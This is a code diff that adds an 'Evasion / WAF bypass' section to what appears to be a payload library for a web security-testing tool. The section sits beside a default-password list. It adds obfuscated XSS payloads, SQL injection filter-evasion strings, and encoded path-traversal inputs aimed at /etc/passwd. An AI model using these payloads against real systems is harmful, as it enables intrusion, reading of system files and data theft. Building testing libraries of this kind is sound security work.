@@ -135,6 +135,33 @@ _LIBRARY: dict[str, dict[str, tuple[str, list[str]]]] = {
             "admin", "password", "123456", "admin123", "root", "changeme", "letmein", "P@ssw0rd",
             "welcome", "qwerty", "password1"]),
     },
+    "Evasion / WAF bypass": {
+        "WAF bypass — XSS": ("Obfuscated XSS variants to slip past signature filters (use in-scope only)", [
+            "<svg/onload=alert(1)>",
+            "<img src=x onerror=alert(1)>",
+            "<ScRiPt>alert(1)</ScRiPt>",
+            "<svg><script>alert&#40;1&#41;</script>",
+            "javascript:/*--></title></style></textarea></script><svg onload=alert(1)>",
+            "<img src=x onerror=\"&#97;lert(1)\">",
+            "<a href=\"jav&#x09;ascript:alert(1)\">x</a>",
+            "<x onclick=alert(1) autofocus tabindex=1>"]),
+        "WAF bypass — SQLi": ("Comment/encoding tricks that defeat naive SQL keyword filters", [
+            "'/**/OR/**/1=1-- -",
+            "' OR 1=1-- -",
+            "'/*!50000OR*/'1'='1",
+            "' UNI/**/ON SEL/**/ECT 1,2,3-- -",
+            "%27%20OR%201%3D1--%20-",
+            "' OR/**/'1'='1",
+            "'+OR+1=1--+-",
+            "' oR 1=1-- -"]),
+        "WAF bypass — path/encoding": ("Path-traversal & encoding evasions", [
+            "..%2f..%2f..%2fetc%2fpasswd",
+            "..%252f..%252f..%252fetc%252fpasswd",
+            "....//....//etc/passwd",
+            "%2e%2e/%2e%2e/etc/passwd",
+            "..%c0%af..%c0%afetc/passwd",
+            "/%2e/etc/passwd"]),
+    },
 }
 
 LISTS: dict[str, list[str]] = {}
